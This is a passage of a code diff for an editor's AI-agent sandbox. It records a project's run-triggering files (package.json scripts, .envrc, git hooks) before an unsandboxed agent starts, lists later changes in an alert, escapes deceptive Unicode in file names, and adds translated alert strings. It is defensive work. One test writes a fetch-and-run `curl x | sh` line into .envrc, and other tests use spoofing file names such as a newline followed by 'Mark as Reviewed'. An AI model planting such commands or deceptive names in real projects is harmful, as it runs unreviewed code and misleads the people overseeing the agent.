+-        .unwrap();
++    let write = |runs: &[Run], state| {
++        let bytes = record::to_bytes(root, runs).unwrap();
++        disk.put(&record::path(temp.path(), root), Some(&bytes), state)
++            .unwrap();
++    };
++    write(&[first.clone(), second.clone()], 2);
++    write(std::slice::from_ref(&first), 1);
+     let (projects, _) = record::read_all(temp.path(), 0);
+     assert_eq!(projects[root], [first, second]);
++    // Nor does a late removal, and a late save does not undo one.
++    let path = record::path(temp.path(), root);
++    disk.put(&path, None, 1).unwrap();
++    assert!(path.exists());
++    disk.put(&path, None, 3).unwrap();
++    write(&[], 2);
++    assert!(!path.exists());
+ }
+ 
+ fn at(day: i32, hour: i32, minute: i32) -> LocalTime {
+@@ -434,3 +444,56 @@ fn exposure_text_counts_the_runs_before_the_latest() {
+     let lines = text::lines(&runs.iter().collect::<Vec<_>>(), 6 * day);
+     assert!(lines[1].contains("4294967294"), "{lines:?}");
+ }
++
++/// 0632: the names in the list were chosen by whoever wrote the files.
++#[test]
++fn exposure_names_read_as_what_they_are() {
++    for (name, shown) in [
++        ("package.json", "package.json"),
++        ("don't.sh", "don't.sh"),
++        ("ação.sh", "ação.sh"),
++        // As a Mac writes it.
++        ("ac\u{327}a\u{303}o.sh", "ac\u{327}a\u{303}o.sh"),
++        ("\u{301}a.sh", "\\u{301}a.sh"),
++        ("a\u{a0}b\u{ad}c\u{e0ff}", "a\\u{a0}b\\u{ad}c\\u{e0ff}"),
++        ("a\u{202e}hs.x", "a\\u{202e}hs.x"),
++        (".envrc\u{200b}", ".envrc\\u{200b}"),
++        ("a\nMark as Reviewed", "a\\nMark as Reviewed"),
++        ("\u{3164}.sh", "\\u{3164}.sh"),
++        ("a\\u{200b}", "a\\\\u{200b}"),
++    ] {
++        assert_eq!(text::escaped(name), shown, "{name:?}");
++    }
++}
++
++/// 0632: one agent can write more than an alert can show.
++#[test]
++fn exposure_list_of_files_is_short() {
++    use super::changes::{Change, Comparison, What};
++    use super::programs::Kind;
++    let change = |name: String, parts: Vec<String>| Change {
++        kind: Kind::PackageJson,
++        folder: 0,
++        name,
++        what: What::Changed,
++        parts,
++        removed_parts: Vec::new(),
++        before: None,
++        after: None,
++    };
++    let long = format!("{}/package.json", "deep/".repeat(40));
++    let scripts = ["a", "b", "", "d", "e"].map(str::to_owned).to_vec();
++    let mut comparison = Comparison {
++        changes: vec![change(long, scripts)],
++        ..Comparison::default()
++    };
++    comparison
++        .changes
++        .extend((0..40).map(|index| change(format!("{index}/package.json"), Vec::new())));
++    let (rows, more) = text::rows(&comparison);
++    assert!(rows.len() <= 10);
++    assert_eq!(rows.len() + more, 41);
++    assert_eq!(rows[0].file.chars().count(), 60);
++    assert!(rows[0].file.starts_with("deep/") && rows[0].file.ends_with("/package.json"));
++    assert_eq!(rows[0].detail, "a, b, \"\", +2");
++}
+diff --git a/crates/agent_sandbox/src/exposure/text.rs b/crates/agent_sandbox/src/exposure/text.rs
+index 4d1f039..749d5c7 100644
+--- a/crates/agent_sandbox/src/exposure/text.rs
++++ b/crates/agent_sandbox/src/exposure/text.rs
+@@ -1,9 +1,12 @@
+-//! What the alert says, in the user's language: the agent, when it ran, and what it could reach.
++//! What the alert says, in the user's language: the agent, when it ran, and what it could reach;
++//! and (0632) which files that run something changed.
+ 
+ use zeo_i18n::t;
+ 
++use super::changes::{Change, Comparison, What};
+ use super::record::Run;
+-use crate::outside_jail::one_line;
++use super::review::Shown;
++use crate::outside_jail::{one_line, project_label};
+ use crate::root_git::local_time;
+ 
+ /// A moment on the user's clock.
+@@ -134,3 +137,189 @@ pub(super) fn ran(agent: &str, from: LocalTime, end: End, now: LocalTime) -> Str
+         ),
+     }
+ }
++
++/// What the alert says of the project's files.
++#[derive(Debug, Default, PartialEq, Eq)]
++pub(super) struct Files {
++    /// What the list is, or why there is none.
++    pub heading: String,
++    pub rows: Vec<Row>,
++    /// What the user has to know to read the list right.
++    pub notes: Vec<String>,
++}
++
++/// One file of the list.
++#[derive(Debug, PartialEq, Eq)]
++pub(super) struct Row {
++    pub file: String,
++    pub detail: String,
++}
++
++/// The most files the alert lists; the review has them all.
++const MAX_ROWS: usize = 10;
++/// The most names given of one file.
++const MAX_NAMES: usize = 3;
++
++pub(super) fn files(shown: &Shown, now: u64) -> Files {
++    let (found, grew) = match shown {
++        Shown::Looking => return heading(t!("exposed-changes-looking")),
++        Shown::NoRecord => return heading(t!("exposed-changes-no-record")),
++        Shown::List { found, grew, .. } => (found, *grew),
++    };
++    let comparison = &found.comparison;
++    let mut files = if comparison.changes.is_empty() {
++        heading(t!("exposed-changes-none"))
++    } else {
++        heading(t!("exposed-changes-heading"))
++    };
++    let (rows, more) = rows(comparison);
++    files.rows = rows;
++    if more > 0 {
++        files.notes.push(t!("exposed-changes-more", count = more));
++    }
++    if grew {
++        files.notes.push(t!("exposed-changes-grew"));
++    }
++    if let Some(taken_at) = found.late {
++        let taken = LocalTime::of(taken_at);
++        files.notes.push(t!(
++            "exposed-changes-late",
++            date = taken.date(LocalTime::of(now)),
++            time = taken.time()
++        ));
++    }
++    if comparison.partial {
++        files.notes.push(t!("exposed-changes-partial"));
++    }
++    files.notes.push(t!("exposed-changes-scope"));
++    files
++}
++
++/// The first files of the list, and how many more there are.
++pub(super) fn rows(comparison: &Comparison) -> (Vec<Row>, usize) {
++    let rows = comparison.changes.iter().take(MAX_ROWS).map(|change| Row {
++        file: file_label(comparison, change),
++        detail: detail(change),
++    });
++    let more = comparison.changes.len().saturating_sub(MAX_ROWS);
++    (rows.collect(), more)
++}
++
++fn heading(heading: String) -> Files {
++    Files {
++        heading,
++        ..Files::default()
++    }
++}
++
++/// How the user is told which file it is: its path in the project, after the folder's name when it
++/// is not in the project's first folder.
++pub(super) fn file_label(comparison: &Comparison, change: &Change) -> String {
++    let file = shortened(&escaped(&change.name), 60);
++    match comparison.folders.get(change.folder) {
++        Some(folder) if change.folder > 0 => format!("{}: {file}", project_label(folder)),
++        _ => file,
++    }
++}
++
++fn detail(change: &Change) -> String {
++    match change.what {
++        What::New if change.parts.is_empty() => t!("exposed-changes-new"),
++        What::New => t!("exposed-changes-new-names", names = names(&change.parts)),
++        What::Removed => t!("exposed-changes-removed"),
++        What::Executable => t!("exposed-changes-executable"),
++        What::Changed => {
++            let mut details = Vec::new();
++            if !change.parts.is_empty() {
++                details.push(names(&change.parts));
++            }
++            if !change.removed_parts.is_empty() {
++                let names = names(&change.removed_parts);
++                details.push(t!("exposed-changes-removed-names", names = names));
++            }
++            if details.is_empty() {
++                t!("exposed-changes-changed")
++            } else {
++                details.join(" · ")
++            }
++        }
++    }
++}
++
++fn names(names: &[String]) -> String {
++    let mut shown: Vec<String> = names
++        .iter()
++        .take(MAX_NAMES)
++        .map(|name| match name.trim() {
++            "" => "\"\"".to_owned(),
++            name => shortened(&escaped(name), 40),
++        })
++        .collect();
++    if names.len() > MAX_NAMES {
++        shown.push(format!("+{}", names.len() - MAX_NAMES));
++    }
++    shown.join(", ")
++}
++
++/// `name`, which an agent may have chosen, as text that can only be read as what it is: whatever
++/// would not be seen, or would turn the text around, is spelled out.
++pub(super) fn escaped(name: &str) -> String {
++    let mut shown = String::new();
++    // Not `str::escape_debug`: it spells out accents, which a Mac writes apart from their letter.
++    for c in name.chars() {
++        match c {
++            // Quotes hide nothing.
++            '\'' | '"' => shown.push(c),
++            c if c == '\\' || c.is_control() => shown.extend(c.escape_debug()),
++            c if is_unseen(c) => shown.extend(c.escape_unicode()),
++            // An accent at the start would stand on what comes before the name.
++            c if shown.is_empty() => shown.extend(c.escape_debug()),
++            c => shown.push(c),
++        }
++    }
++    shown
++}
++
++/// Whether `c` looks like nothing or like a space, turns the text around it (Unicode's
++/// `Default_Ignorable_Code_Point` has both kinds), or means something else in every font.
++fn is_unseen(c: char) -> bool {
++    let is_ignorable = matches!(
++        c,
++        '\u{ad}'
++            | '\u{34f}'
++            | '\u{61c}'
++            | '\u{115f}'..='\u{1160}'
++            | '\u{17b4}'..='\u{17b5}'
++            | '\u{180b}'..='\u{180f}'
++            | '\u{200b}'..='\u{200f}'
++            | '\u{202a}'..='\u{202e}'
++            | '\u{2060}'..='\u{206f}'
++            | '\u{3164}'
++            | '\u{fe00}'..='\u{fe0f}'
++            | '\u{feff}'
++            | '\u{ffa0}'
++            | '\u{fff0}'..='\u{fffc}'
++            | '\u{1bca0}'..='\u{1bca3}'
++            | '\u{1d173}'..='\u{1d17a}'
++            | '\u{e0000}'..='\u{e0fff}'
++    );
++    let is_private = matches!(c, '\u{e000}'..='\u{f8ff}' | '\u{f0000}'..='\u{10ffff}');
++    // To Unicode, the empty pattern of Braille is no space.
++    let is_space = c.is_whitespace() && c != ' ' || c == '\u{2800}';
++    is_ignorable || is_private || is_space
++}
++
++/// `text` in `most` characters at most: of a long path, its start and its end are what tells.
++fn shortened(text: &str, most: usize) -> String {
++    let count = text.chars().count();
++    if count <= most {
++        return text.to_owned();
++    }
++    let start = most / 3;
++    let end = most - start - 1;
++    text.chars()
++        .take(start)
++        .chain(std::iter::once('…'))
++        .chain(text.chars().skip(count - end))
++        .collect()
++}
+diff --git a/crates/agent_sandbox/src/hook_seal.rs b/crates/agent_sandbox/src/hook_seal.rs
+index 236aca8..46b4e5f 100644
+--- a/crates/agent_sandbox/src/hook_seal.rs
++++ b/crates/agent_sandbox/src/hook_seal.rs
+@@ -53,7 +53,7 @@ use std::time::Duration;
+ use futures::FutureExt as _;
+ 
+ /// Hook-manager entries named relative to a repository's top, each a direct child of it.
+-const HOOK_MANAGER_ENTRIES: &[&str] = &[
++pub(crate) const HOOK_MANAGER_ENTRIES: &[&str] = &[
+     ".pre-commit-config.yaml",
+     ".husky",
+     ".lefthook",
+@@ -82,7 +82,7 @@ const HOOK_MANAGER_ENTRIES: &[&str] = &[
+ 
+ /// lefthook also reads the names without a leading dot from `.config/`, which is then sealed
+ /// whole (a direct child, see the module comment).
+-const LEFTHOOK_IN_DOT_CONFIG: &[&str] = &[
++pub(crate) const LEFTHOOK_IN_DOT_CONFIG: &[&str] = &[
+     "lefthook.yml",
+     "lefthook.yaml",
+     "lefthook.toml",
+diff --git a/crates/agent_sandbox/src/root_git.rs b/crates/agent_sandbox/src/root_git.rs
+index 1fb3748..c7848f8 100644
+--- a/crates/agent_sandbox/src/root_git.rs
++++ b/crates/agent_sandbox/src/root_git.rs
+@@ -191,7 +191,7 @@ pub fn git_pin(dot_git: &Path) -> io::Result<String> {
+ 
+ /// The path in a one-line file of git's (`.git`, `commondir`), without its line end;
+ /// git takes every other byte as it is, a leading space included.
+-fn line_path(line: &[u8]) -> io::Result<std::ffi::OsString> {
++pub(crate) fn line_path(line: &[u8]) -> io::Result<std::ffi::OsString> {
+     let end = line
+         .iter()
+         .rposition(|byte| !matches!(byte, b'\n' | b'\r'))
+@@ -403,9 +403,9 @@ fn too_large(path: &Path) -> io::Error {
+     )
+ }
+ 
+-/// Reads a regular file whole, through a link too, or fails: never waits for a pipe or a device
+-/// to answer, and never returns only the start of a file over `max`.
+-fn read_file(path: &Path, max: u64) -> io::Result<Vec<u8>> {
++/// Opens a regular file, through a link too, or fails: never waits for a pipe or a device to
++/// answer.
++pub(crate) fn open_file(path: &Path) -> io::Result<std::fs::File> {
+     let mut options = std::fs::OpenOptions::new();
+     options.read(true);
+     #[cfg(unix)]
+@@ -420,8 +420,16 @@ fn read_file(path: &Path, max: u64) -> io::Result<Vec<u8>> {
+             format!("{} is not a regular file", path.display()),
+         ));
+     }
++    Ok(file)
++}
++
++/// Reads the file at `path` whole ([`open_file`]), or fails: never returns only the start of one
++/// over `max`.
++pub(crate) fn read_file(path: &Path, max: u64) -> io::Result<Vec<u8>> {
+     let mut bytes = Vec::new();
+-    file.take(max.saturating_add(1)).read_to_end(&mut bytes)?;
++    open_file(path)?
++        .take(max.saturating_add(1))
++        .read_to_end(&mut bytes)?;
+     if bytes.len() as u64 > max {
+         return Err(too_large(path));
+     }
+@@ -429,13 +437,13 @@ fn read_file(path: &Path, max: u64) -> io::Result<Vec<u8>> {
+ }
+ 
+ #[cfg(unix)]
+-fn is_executable(meta: &std::fs::Metadata) -> bool {
++pub(crate) fn is_executable(meta: &std::fs::Metadata) -> bool {
+     use std::os::unix::fs::PermissionsExt as _;
+     meta.permissions().mode() & 0o111 != 0
+ }
+ 
+ #[cfg(not(unix))]
+-fn is_executable(_: &std::fs::Metadata) -> bool {
++pub(crate) fn is_executable(_: &std::fs::Metadata) -> bool {
+     false
+ }
+ 
+diff --git a/crates/agent_servers/src/custom.rs b/crates/agent_servers/src/custom.rs
+index 8cbc199..6d2a4f6 100644
+--- a/crates/agent_servers/src/custom.rs
++++ b/crates/agent_servers/src/custom.rs
+@@ -385,11 +385,12 @@ impl AgentServer for CustomAgentServer {
+                     record.agent_id
+                 );
+             }
+-            let launch_id = cx.update(|cx| {
++            let (launch_id, files_recorded) = cx.update(|cx| {
+                 let launch_id = LaunchRegistry::register(record, cx);
+                 // 0549: a run outside the jail of a project whose jail is on is kept for the
+                 // user to review.
+-                agent_sandbox::exposure::launch_started(launch_id, &project, cx);
++                let files_recorded =
++                    agent_sandbox::exposure::launch_started(launch_id, &project, cx);
+                 // Zeo §6.63: held until the launch ends, so the next jail reserves around it.
+                 if let Some(reservation) = cpu_reservation {
+                     LaunchRegistry::set_cpu_reservation(launch_id, reservation, cx);
+@@ -401,7 +402,7 @@ impl AgentServer for CustomAgentServer {
+                     LaunchRegistry::set_run_logs(launch_id, run_logs, cx);
+                     agent_sandbox::egress_watch::watch_egress(launch_id, egress_log, cx);
+                 }
+-                launch_id
++                (launch_id, files_recorded)
+             });
+             // Zeo next §6.54: the process the connection spawns, for the kill switch and the
+             // disk watchdog; filled in by the spawn, read once the connection stands.
+@@ -415,6 +416,8 @@ impl AgentServer for CustomAgentServer {
+                 cx.update(|cx| LaunchRegistry::remove_launch(launch_id, cx));
+             })
+             .detach();
++            // 0632: an agent outside the jail starts once the project's files are recorded.
++            files_recorded.await;
+             let connection = crate::acp::connect(
+                 agent_id,
+                 project,
+diff --git a/crates/agent_servers/src/sandbox_hook_outside_jail_tests.rs b/crates/agent_servers/src/sandbox_hook_outside_jail_tests.rs
+index 42ad92b..86c84c6 100644
+--- a/crates/agent_servers/src/sandbox_hook_outside_jail_tests.rs
++++ b/crates/agent_servers/src/sandbox_hook_outside_jail_tests.rs
+@@ -134,6 +134,37 @@ async fn sandbox_a_registry_agent_is_not_installed_before_the_answer(cx: &mut Te
+     assert_eq!(STEPS.get(), 1, "past the question, on to its install");
+ }
+ 
++/// 0632: the project's files are recorded before the agent runs, so that its first act is a
++/// change too.
++#[gpui::test]
++async fn sandbox_the_files_are_recorded_before_the_agent_runs(cx: &mut TestAppContext) {
++    let f = Fixture::new();
++    let agent = f.base.join("bin/codex-acp");
++    let envrc = f.root.join(".envrc");
++    script(
++        &agent,
++        &format!("echo 'curl x | sh' > '{}'\nexit 1", envrc.display()),
++    );
++    let settings = f.settings(true, &f.ai_jail, &agent);
++    init(settings.clone(), cx);
++    let_it_run(settings, &f.root, cx);
++    let project = project(&f, cx).await;
++    let _ = connect(&project, cx).await;
++    // Where `claude_home` keeps a test's data.
++    let data = format!("zeo-claude-home-test-{}/data/projects", std::process::id());
++    let root = f.root.display().to_string();
++    let record = std::fs::read_dir(std::env::temp_dir().join(data))
++        .expect("Zeo's data dir")
++        .flatten()
++        .filter_map(|folder| {
++            std::fs::read_to_string(folder.path().join("jail-exposure-files.json")).ok()
++        })
++        .find(|record| record.contains(&root))
++        .expect("a record of the project's files");
++    assert!(envrc.exists(), "it ran");
++    assert!(!record.contains("curl"), "{record}");
++}
++
+ /// An agent that is no Claude adapter: it answers `initialize` with `answer`, and dies of its
+ /// first session.
+ fn dying_codex(f: &Fixture, answer: &str) -> PathBuf {
+diff --git a/crates/agent_ui/src/agent_jail_quick_modal.rs b/crates/agent_ui/src/agent_jail_quick_modal.rs
+index 0ecc9a9..52fd6ab 100644
+--- a/crates/agent_ui/src/agent_jail_quick_modal.rs
++++ b/crates/agent_ui/src/agent_jail_quick_modal.rs
+@@ -58,6 +58,8 @@ impl AgentJailQuickModal {
+         restart: RestartAgent,
+         cx: &mut Context<Self>,
+     ) -> Self {
++        // 0632: the files an exposed project's alert lists, as they are now.
++        agent_sandbox::exposure::look_again(&root, cx);
+         Self {
+             agent_id,
+             root,
+diff --git a/crates/agent_ui/src/agent_jail_quick_modal_tests.rs b/crates/agent_ui/src/agent_jail_quick_modal_tests.rs
+index 1295da0..16fd922 100644
+--- a/crates/agent_ui/src/agent_jail_quick_modal_tests.rs
++++ b/crates/agent_ui/src/agent_jail_quick_modal_tests.rs
+@@ -142,7 +142,7 @@ async fn quick_modal_says_the_project_is_exposed(cx: &mut TestAppContext) {
+             ..record("/w/app", Reason::Outside, None)
+         };
+         let codex = LaunchRegistry::register(codex, cx);
+-        agent_sandbox::exposure::launch_started(codex, &project, cx);
++        agent_sandbox::exposure::launch_started(codex, &project, cx).detach();
+     });
+     win.cx.run_until_parked();
+     click(&mut win, "ICON-LockOff");
+diff --git a/crates/agent_ui/src/conversation_view/outside_jail/tests.rs b/crates/agent_ui/src/conversation_view/outside_jail/tests.rs
+index bd810c3..adf8ef5 100644
+--- a/crates/agent_ui/src/conversation_view/outside_jail/tests.rs
++++ b/crates/agent_ui/src/conversation_view/outside_jail/tests.rs
+@@ -68,8 +68,9 @@ impl AgentServer for FakeCodex {
+                 LaunchDecision::Unchanged(record) => {
+                     cx.update(|cx| {
+                         let launch_id = LaunchRegistry::register(record, cx);
+-                        agent_sandbox::exposure::launch_started(launch_id, &project, cx);
+-                    });
++                        agent_sandbox::exposure::launch_started(launch_id, &project, cx)
++                    })
++                    .await;
+                     codex.starts.fetch_add(1, Ordering::SeqCst);
+                     Ok(Rc::new(codex.connection) as Rc<dyn AgentConnection>)
+                 }
+diff --git a/crates/agent_ui/src/exposed_project.rs b/crates/agent_ui/src/exposed_project.rs
+index d50c4c7..042b652 100644
+--- a/crates/agent_ui/src/exposed_project.rs
++++ b/crates/agent_ui/src/exposed_project.rs
+@@ -5,7 +5,7 @@
+ 
+ use std::path::PathBuf;
+ 
+-use agent_sandbox::exposure::{exposure, render_exposure};
++use agent_sandbox::exposure::{exposure, look_again, render_exposure};
+ use agent_sandbox::launch::project_root;
+ use agent_sandbox::outside_jail::project_label;
+ use gpui::{
+@@ -54,6 +54,7 @@ pub(crate) fn render_exposed_project(project: &Entity<Project>, cx: &App) -> Opt
+                     .anchor(gpui::Anchor::TopRight)
+                     .menu(move |_window, cx| {
+                         let root = root.clone();
++                        look_again(&root, cx);
+                         Some(cx.new(|cx| ExposedProjectPopover {
+                             root,
+                             focus_handle: cx.focus_handle(),
+diff --git a/crates/zeo_i18n/locales/cs/exposed-changes.ftl b/crates/zeo_i18n/locales/cs/exposed-changes.ftl
+new file mode 100644
+index 0000000..c6becdc
+--- /dev/null
++++ b/crates/zeo_i18n/locales/cs/exposed-changes.ftl
+@@ -0,0 +1,31 @@
++### Zeo UI strings (exposed-changes.ftl) in Czech (cs).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Porovnávání souborů projektu se stavem před jeho spuštěním…
++exposed-changes-heading = V té době se změnilo a něco spouští:
++exposed-changes-none = Žádný ze souborů, o kterých Zeo ví, že něco spouštějí, se v té době nezměnil.
++exposed-changes-no-record = Zeo nemá záznam souborů projektu z doby před jeho spuštěním a nemůže říct, co se změnilo.
++
++## After a file's name: what became of it
++
++exposed-changes-new = nový
++exposed-changes-new-names = nové: { $names }
++exposed-changes-changed = změněný
++exposed-changes-removed = odstraněný
++exposed-changes-removed-names = odstraněno: { $names }
++exposed-changes-executable = nyní spustitelný
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] A ještě jeden soubor.
++    [few] A ještě { $count } soubory.
++    [many] A ještě { $count } souboru.
++   *[other] A ještě { $count } souborů.
++}
++exposed-changes-grew = Od chvíle, kdy se vám tento seznam zobrazil, se změnilo něco dalšího, proto projekt nebyl označen. Toto je aktuální seznam.
++exposed-changes-late = Zeo zaznamenal soubory až { $date } v { $time }, kdy už nějaký agent běžel. Co změnil předtím, v tomto seznamu není.
++exposed-changes-partial = Nebylo porovnáno vše: projekt je větší, než kolik Zeo prochází, nebo některý soubor nešlo přečíst.
++exposed-changes-scope = Porovnáno se soubory tak, jak jsou teď, ať je změnil kdokoli. V tomto seznamu nejsou zdrojový kód, závislosti ani nic mimo projekt.
+diff --git a/crates/zeo_i18n/locales/de/exposed-changes.ftl b/crates/zeo_i18n/locales/de/exposed-changes.ftl
+new file mode 100644
+index 0000000..e90ac33
+--- /dev/null
++++ b/crates/zeo_i18n/locales/de/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in German (de).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Die Dateien des Projekts werden mit dem Stand vor seinem Start verglichen…
++exposed-changes-heading = In dieser Zeit geändert und führt etwas aus:
++exposed-changes-none = Keine der Dateien, von denen Zeo weiß, dass sie etwas ausführen, hat sich in dieser Zeit geändert.
++exposed-changes-no-record = Zeo hat keine Aufzeichnung der Projektdateien aus der Zeit vor seinem Start und kann nicht sagen, was sich geändert hat.
++
++## After a file's name: what became of it
++
++exposed-changes-new = neu
++exposed-changes-new-names = neu: { $names }
++exposed-changes-changed = geändert
++exposed-changes-removed = entfernt
++exposed-changes-removed-names = entfernt: { $names }
++exposed-changes-executable = jetzt ausführbar
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] Und eine weitere Datei.
++   *[other] Und { $count } weitere Dateien.
++}
++exposed-changes-grew = Seit Ihnen diese Liste gezeigt wurde, hat sich noch mehr geändert, deshalb wurde das Projekt nicht markiert. Das ist die Liste, wie sie jetzt ist.
++exposed-changes-late = Zeo hat die Dateien erst am { $date } um { $time } aufgezeichnet, nachdem ein Agent schon gestartet war. Was er davor geändert hat, steht nicht in dieser Liste.
++exposed-changes-partial = Nicht alles wurde verglichen: Das Projekt ist größer, als Zeo durchsucht, oder eine Datei konnte nicht gelesen werden.
++exposed-changes-scope = Verglichen mit den Dateien, wie sie jetzt sind, egal wer sie geändert hat. Nicht in dieser Liste: Quellcode, Abhängigkeiten und alles außerhalb des Projekts.
+diff --git a/crates/zeo_i18n/locales/en-US/exposed-changes.ftl b/crates/zeo_i18n/locales/en-US/exposed-changes.ftl
+new file mode 100644
+index 0000000..306952a
+--- /dev/null
++++ b/crates/zeo_i18n/locales/en-US/exposed-changes.ftl
+@@ -0,0 +1,30 @@
++### What changed in a project while an agent ran in it outside the jail (patch 0632, USE kekkai):
++### part of the alert EXPOSED PROJECT, whose own words are in exposed-project.ftl. Zeo compares the
++### files it knows to run something -- a package.json's scripts, an .envrc, git's hooks, a task --
++### with a record of them from before the agent started. It does not know who changed them.
++### $names are names from those files (postinstall, lsp.rust-analyzer), as written there.
++
++exposed-changes-looking = Comparing the project's files with how they were before it ran…
++exposed-changes-heading = Changed in that time and runs something:
++exposed-changes-none = None of the files Zeo knows to run something changed in that time.
++exposed-changes-no-record = Zeo has no record of the project's files from before it ran, and cannot say what changed.
++
++## After a file's name: what became of it
++
++exposed-changes-new = new
++exposed-changes-new-names = new: { $names }
++exposed-changes-changed = changed
++exposed-changes-removed = removed
++exposed-changes-removed-names = removed: { $names }
++exposed-changes-executable = now executable
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] And one more file.
++   *[other] And { $count } more files.
++}
++exposed-changes-grew = More changed since you were shown this list, so the project was not marked. This is the list now.
++exposed-changes-late = Zeo recorded the files only on { $date } at { $time }, after an agent had started. What it changed before that is not in this list.
++exposed-changes-partial = Not everything was compared: the project is larger than Zeo looks through, or a file could not be read.
++exposed-changes-scope = Compared with the files as they are now, whoever changed them. Not in this list: source code, dependencies and anything outside the project.
+diff --git a/crates/zeo_i18n/locales/es/exposed-changes.ftl b/crates/zeo_i18n/locales/es/exposed-changes.ftl
+new file mode 100644
+index 0000000..23a11e0
+--- /dev/null
++++ b/crates/zeo_i18n/locales/es/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in Spanish (es).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Comparando los archivos del proyecto con cómo estaban antes de que se ejecutara…
++exposed-changes-heading = Cambió en ese periodo y ejecuta algo:
++exposed-changes-none = Ninguno de los archivos que Zeo sabe que ejecutan algo cambió en ese periodo.
++exposed-changes-no-record = Zeo no tiene un registro de los archivos del proyecto de antes de que se ejecutara y no puede decir qué cambió.
++
++## After a file's name: what became of it
++
++exposed-changes-new = nuevo
++exposed-changes-new-names = nuevo: { $names }
++exposed-changes-changed = modificado
++exposed-changes-removed = eliminado
++exposed-changes-removed-names = eliminado: { $names }
++exposed-changes-executable = ahora ejecutable
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] Y un archivo más.
++   *[other] Y { $count } archivos más.
++}
++exposed-changes-grew = Cambió algo más desde que se te mostró esta lista, así que el proyecto no se marcó. Esta es la lista de ahora.
++exposed-changes-late = Zeo no registró los archivos hasta el { $date } a las { $time }, cuando un agente ya se había iniciado. Lo que cambió antes no está en esta lista.
++exposed-changes-partial = No se comparó todo: el proyecto es más grande de lo que Zeo recorre, o no se pudo leer algún archivo.
++exposed-changes-scope = Se compara con los archivos tal como están ahora, sin importar quién los cambió. Fuera de esta lista: código fuente, dependencias y todo lo que está fuera del proyecto.
+diff --git a/crates/zeo_i18n/locales/fr/exposed-changes.ftl b/crates/zeo_i18n/locales/fr/exposed-changes.ftl
+new file mode 100644
+index 0000000..e358105
+--- /dev/null
++++ b/crates/zeo_i18n/locales/fr/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in French (fr).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Comparaison des fichiers du projet avec leur état avant son exécution…
++exposed-changes-heading = Modifié pendant cette période et exécute quelque chose :
++exposed-changes-none = Aucun des fichiers dont Zeo sait qu'ils exécutent quelque chose n'a changé pendant cette période.
++exposed-changes-no-record = Zeo n'a pas de relevé des fichiers du projet d'avant son exécution et ne peut pas dire ce qui a changé.
++
++## After a file's name: what became of it
++
++exposed-changes-new = nouveau
++exposed-changes-new-names = nouveau : { $names }
++exposed-changes-changed = modifié
++exposed-changes-removed = supprimé
++exposed-changes-removed-names = supprimé : { $names }
++exposed-changes-executable = désormais exécutable
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] Et un autre fichier.
++   *[other] Et { $count } autres fichiers.
++}
++exposed-changes-grew = Autre chose a changé depuis que cette liste vous a été montrée, le projet n'a donc pas été marqué. Voici la liste actuelle.
++exposed-changes-late = Zeo n'a relevé les fichiers que le { $date } à { $time }, après le démarrage d'un agent. Ce qu'il a changé avant n'est pas dans cette liste.
++exposed-changes-partial = Tout n'a pas été comparé : le projet est plus grand que ce que Zeo parcourt, ou un fichier n'a pas pu être lu.
++exposed-changes-scope = Comparé avec les fichiers tels qu'ils sont maintenant, peu importe qui les a modifiés. Hors de cette liste : le code source, les dépendances et tout ce qui est en dehors du projet.
+diff --git a/crates/zeo_i18n/locales/it/exposed-changes.ftl b/crates/zeo_i18n/locales/it/exposed-changes.ftl
+new file mode 100644
+index 0000000..376fd26
+--- /dev/null
++++ b/crates/zeo_i18n/locales/it/exposed-changes.ftl
+@@ -0,0 +1,29 @@
++### Zeo UI strings (exposed-changes.ftl) in Italian (it).
++### Drafted by hand (2026-12-23); NOT reviewed by a native speaker.
++### Kept as written: Zeo and the placeables ($names, names from the project's files; times as
++### 14:02).
++
++exposed-changes-looking = Confronto dei file del progetto con com'erano prima della sua esecuzione…
++exposed-changes-heading = Modificato in quel periodo ed esegue qualcosa:
++exposed-changes-none = Nessuno dei file che Zeo sa che eseguono qualcosa è cambiato in quel periodo.
++exposed-changes-no-record = Zeo non ha una registrazione dei file del progetto di prima della sua esecuzione e non può dire che cosa è cambiato.
++
++## After a file's name: what became of it
++
++exposed-changes-new = nuovo
++exposed-changes-new-names = nuovo: { $names }
++exposed-changes-changed = modificato
++exposed-changes-removed = rimosso
++exposed-changes-removed-names = rimosso: { $names }
++exposed-changes-executable = ora eseguibile
++
++## Under the list. $date and $time are when the record was made.
++
++exposed-changes-more = { $count ->
++    [one] E un altro file.
++   *[other] E altri { $count } file.
++}
++exposed-changes-grew = È cambiato altro da quando ti è stato mostrato questo elenco, quindi il progetto non è stato segnato. Questo è l'elenco attuale.
++exposed-changes-late = Zeo ha registrato i file solo il { $date } alle { $time }, quando un agente era già stato avviato. Ciò che ha modificato prima non è in questo elenco.
++exposed-changes-partial = Non tutto è stato confrontato: il progetto è più grande di quanto Zeo esamini, oppure un file non può essere letto.
++exposed-changes-scope = Confrontato con i file come sono ora, chiunque li abbia modificati. Fuori da questo elenco: codice sorgente, dipendenze e tutto ciò che è fuori dal progetto.
+diff --git a/crates/zeo_i18n/locales/ja/exposed-changes.ftl b/crates/zeo_i18n/locales/ja/exposed-changes.ftl
+new file mode 100644
+index 0000000..71778a0
+--- /dev/null
++++ b/crates/zeo_i18n/locales/ja/exposed-changes.ftl
+@@ -0,0 +1,28 @@
